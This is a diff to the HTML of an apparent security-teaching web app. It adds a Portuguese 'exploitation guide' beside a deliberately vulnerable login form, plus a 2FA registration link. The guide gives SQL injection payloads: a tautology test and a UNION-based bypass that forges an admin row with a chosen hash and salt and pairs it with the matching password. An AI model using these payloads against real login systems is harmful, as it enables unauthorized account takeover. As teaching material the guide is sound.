@@ -42,6 +42,7 @@
             <br>
 
 
+            <div style="display:flex; gap:24px; justify-content:center; align-items:flex-start; text-align:left; flex-wrap:wrap">
             <form action="/part1_vulnerable">
                 <table  border="1" cellpadding="1" style="width: 300px; background-color:#f1f1f1">
                     <thead>
@@ -78,6 +79,21 @@
                 </table>
             </form> 
 
+            <div style="max-width:430px; background:#fff8dc; border:1px solid #d4b106; padding:10px; font-size:9.5pt; text-align:left">
+                <b>Guia de exploração &mdash; SQL Injection (formulário vulnerável)</b>
+                <p style="margin:6px 0">A query é <code>...WHERE username='&lt;input&gt;'</code> e a password é validada em Python.</p>
+                <ol style="margin:0; padding-left:18px">
+                    <li><b>Confirmar a injeção</b> &mdash; no campo <i>Username</i>:<br>
+                        <code>' OR '1'='1' -- </code></li>
+                    <li style="margin-top:6px"><b>Bypass de autenticação (UNION)</b> &mdash; devolve-se uma linha forjada cujo <i>hash</i>/<i>salt</i> o atacante controla.<br>
+                        <i>Username:</i><br>
+                        <code style="word-break:break-all">x' UNION SELECT 'admin','5ff466d6b9dd45c5f955eb593ede1f97d8738ea291fcced4e30eee3888f81e8f','00112233445566778899aabbccddeeff' -- </code><br>
+                        <i>Password:</i> <code>pwned123</code><br>
+                        O <i>hash</i> é <code>PBKDF2(pwned123, salt)</code> (gerado com o <code>hashing.py</code>). Resultado: sessão como <b>admin</b> sem a password real.</li>
+                </ol>
+            </div>
+            </div>
+
             <br>
             <br>
 
@@ -113,6 +129,8 @@
                     </tbody>
                 </table>
             </form> 
+            <br>
+            <a href="/register">Não tem conta? Registar (com 2FA)</a>
         </div>
     </body>
 </html>
